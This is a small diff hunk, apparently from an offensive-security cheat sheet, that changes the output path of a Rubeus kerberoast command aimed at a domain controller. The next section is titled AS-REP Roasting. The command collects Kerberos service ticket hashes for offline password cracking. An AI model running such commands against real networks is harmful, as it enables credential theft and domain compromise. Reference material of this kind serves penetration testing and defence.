@@ -468,7 +468,7 @@ Rubeus.exe kerberoast \
   /enctype:aes256 \
   /domain:domain.com \
   /dc:dc01.domain.com \
-  /outfile:C:\Users\<USER>\hash.txt \
+  /outfile:C:\Users\Public\hash.txt \
   /nowrap
 
 # AS-REP Roasting
